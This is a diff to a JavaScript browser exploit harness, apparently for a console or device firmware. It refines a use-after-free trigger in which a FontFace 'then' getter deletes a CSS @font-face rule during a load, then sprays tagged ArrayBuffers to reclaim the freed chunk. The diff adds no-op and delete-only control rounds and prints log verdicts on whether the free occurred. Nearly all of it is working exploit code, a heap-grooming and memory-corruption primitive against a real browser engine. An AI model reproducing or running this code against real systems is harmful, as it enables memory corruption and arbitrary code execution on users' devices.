@@ -204,7 +204,7 @@
      is why upstream sprays exactly 0xb0 ArrayBuffers, one per hole. Delete
      nothing and the UAF chunk is the only free chunk of its class, so the
      first allocation of that class takes it. */
-  async function attemptPlan(plan, statusOff, timeoutMs, family, deleteFillers, scatter, lazy) {
+  async function attemptPlan(plan, statusOff, timeoutMs, family, deleteFillers, scatter, lazy, op, suffix) {
     var t0 = Date.now();
     var slots = [];
     var fired = false;
@@ -214,6 +214,11 @@
     var fam = family || "Helvetica";
     var sprayRule = "@font-face { font-family: spray; src: local(" + fam +
       " Bold); unicode-range: U+0043; }";
+    /* a fresh dead URL per attempt. reusing one URL means the second attempt
+       reads the first attempt's cached failure and settles in 12ms, which is
+       exactly the confound this run exists to remove. */
+    var uafRule = "@font-face { font-family: b; src: url(missing-" +
+      (suffix || "0") + ".woff); unicode-range: U+0042; }";
 
     var hadThen = Object.prototype.hasOwnProperty.call(FontFace.prototype, "then");
     var oldThen = hadThen ? Object.getOwnPropertyDescriptor(FontFace.prototype, "then") : null;
@@ -234,7 +239,7 @@
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
       var uafIndex = style.sheet.cssRules.length;
-      style.sheet.insertRule(UAF_RULE, style.sheet.cssRules.length);
+      style.sheet.insertRule(uafRule, style.sheet.cssRules.length);
       for (i = FILLER_RULES / 2; i < FILLER_RULES; i++) {
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
@@ -262,9 +267,16 @@
             fired = true;
             step("2 getter");
             try {
+              if (op === "noop") {
+                /* control: the getter fires, the rule stays. same page, same
+                   URL class, same wait. if this settles and the delete does
+                   not, the delete is the cause and the fetch is exonerated. */
+                step("3 kept");
+              } else {
               style.sheet.deleteRule(uafIndex);
               void document.body.offsetTop;
               step("3 freed");
+              }
 
               if (deleteFillers) {
                 for (var j = style.sheet.cssRules.length - 1; j >= 0; j--) {
@@ -275,6 +287,9 @@
                 void document.body.offsetTop;
               }
 
+              if (op === "noop" || op === "deleteOnly") {
+                step("4 skip " + (op === "noop" ? "kept" : "nospray"));
+              } else {
               step("4 spray");
               for (var pi = 0; pi < plan.length; pi++) {
                 var size = plan[pi].size;
@@ -293,6 +308,7 @@
                   dv.setUint32(8, tag, true);
                   slots.push({ buf: ab, size: size, tag: tag });
                 }
+              }
               }
             } catch (e) {
               firedError = String(e && e.message ? e.message : e);
@@ -322,6 +338,8 @@
         free: !!deleteFillers,
         scatter: !!scatter,
         lazy: !!lazy,
+        op: op || "full",
+        url: "missing-" + (suffix || "0") + ".woff",
         fired: fired,
         firedError: firedError,
         timedOut: !!loaded.timedOut,
@@ -406,7 +424,7 @@
   function oneLine(r) {
     var s = "sizes=" + r.plan.length + " bufs=" + r.count +
       " free=" + (r.free ? "fillers" : "none") +
-      " mode=" + (r.lazy ? "lazy" : r.scatter ? "scatter" : "clean") + " alloc=" + r.alloc +
+      " mode=" + r.op + " alloc=" + r.alloc +
       " status=0x" + r.statusOff.toString(16) +
       " fired=" + r.fired + " fonts=" + r.fontCount;
     if (r.timedOut) s += " TIMEOUT";
@@ -525,36 +543,37 @@
     log("");
     log("=== mixed sweep: " + MIX.length + " sizes, status=0x" + status.toString(16) + " ===");
     log("  dig=" + intArg("dig", 1) + " deep=" + intArg("deep", 24) +
-      " rounds=" + intArg("rounds", 1) + " fill=" + FILLER_RULES + " wait=" + timeoutMs + "ms");
+      " rounds=" + intArg("rounds", 2) + " fill=" + FILLER_RULES + " wait=" + timeoutMs + "ms");
 
     var steps = [
-      /* cheap control: one buffer per class, the status written at 0x7a. */
-      { free: false, per: intArg("dig", 1), scatter: false, lazy: false,
-        label: "clean, 1 per class" },
-      /* the shot. the load hangs, which means the face was freed while the set
-         still held it -- so the chunk exists somewhere and the only question
-         left is which size class, and whether ArrayBuffer data is even in the
-         same allocator. scatter puts Success at every offset, and 32 buffers
-         per class walks 32 chunks deep in every class at once. */
-      { free: false, per: intArg("deep", 32), scatter: true, lazy: false,
-        label: "scatter, 32 per class" },
-      /* controls, only with ?rounds=3 or more. */
-      { free: false, per: intArg("dig", 1), scatter: true, lazy: false,
-        label: "scatter, 1 per class" },
-      { free: false, per: intArg("dig", 1), scatter: true, lazy: true,
-        label: "lazy, getter on B" },
-      { free: true, per: intArg("deep", 32), scatter: true, lazy: false,
-        label: "scatter, fillers freed" }
+      /* CONTROL. identical to the real trigger except the getter leaves the
+         rule alone. same local family, same dead-URL class, same wait, no
+         delete, no spray, nothing freed. whatever this round settles at is
+         the cost of the failed fetch and nothing else. */
+      { free: false, per: 0, scatter: false, lazy: false, op: "noop", url: "1",
+        label: "control, getter fires, rule kept" },
+      /* THE QUESTION. delete the rule, free the face, spray nothing. if this
+         hangs while the control settles, the delete did it -- the face is
+         gone and the load is pointing at nothing. if both settle the same
+         way, the fetch was always the story and the free never fired. */
+      { free: false, per: 0, scatter: false, lazy: false, op: "deleteOnly", url: "2",
+        label: "delete only, no spray" },
+      /* THE RECLAIM, only with ?rounds=3 or more. its own dead URL, so it
+         pays its own fetch and cannot hide behind a cached failure. */
+      { free: false, per: intArg("dig", 1), scatter: true, lazy: false, op: "full", url: "3",
+        label: "delete + scatter, 1 per class" }
     ];
-    var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 1)));
+    var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 2)));
 
     var hit = null;
+    var control = null;
     for (var round = 0; round < rounds; round++) {
       var step = steps[round];
       log("  round " + (round + 1) + ": " + step.label +
         ", " + step.per + " per size = " + (MIX.length * step.per) + " buffers, " +
         Math.round(MIX.length * step.per * 0.28) + " KB");
-      var r = await attemptPlan(planOf(MIX, step.per), status, timeoutMs, fam, step.free, step.scatter, step.lazy);
+      var plan = step.per > 0 ? planOf(MIX, step.per) : [];
+      var r = await attemptPlan(plan, status, timeoutMs, fam, step.free, step.scatter, step.lazy, step.op, step.url);
       saveRun("mix-" + round, r);
       log("    " + oneLine(r));
       var fl = faceLines(r);
@@ -568,9 +587,33 @@
         log("      the free happened, the size is right, status is wrong.");
         break;
       }
-      log("    settle time above is the verdict:");
-      log("      reject at 4-8s  -> the face errored normally, no dangling read");
-      log("      TIMEOUT at " + timeoutMs + "ms -> it never settles, the face is gone");
+      if (round === 0) {
+        control = r;
+      } else if (round === 1 && control) {
+        var c = control;
+        log("");
+        log("    === verdict ===");
+        log("    control (rule kept):   " + (c.timedOut ? "TIMEOUT" : "settled") +
+          " at " + c.ms + "ms, faces=" + c.fontCount);
+        log("    delete  (rule gone):   " + (r.timedOut ? "TIMEOUT" : "settled") +
+          " at " + r.ms + "ms, faces=" + r.fontCount);
+        if (c.timedOut && r.timedOut) {
+          log("    both hang. the fetch never settles on this browser either way --");
+          log("    this probe cannot see the free. network confound, not evidence.");
+        } else if (c.timedOut && !r.timedOut) {
+          log("    control hangs, delete settles. contradictory, reload and run again.");
+        } else if (!c.timedOut && r.timedOut) {
+          log("    CONTROL SETTLES, DELETE HANGS.");
+          log("    the only difference is deleteRule. the face was freed while the");
+          log("    set held it. the free is real on 14.04 and the reclaim is the");
+          log("    only thing left.");
+        } else {
+          log("    both settle. delete of " + (r.ms - c.ms) + "ms delta.");
+          log("    if the delete is not slower than the control, no dangling read");
+          log("    happened -- the primitive is patched on this firmware.");
+        }
+        log("");
+      }
     }
 
     if (hit === null) {
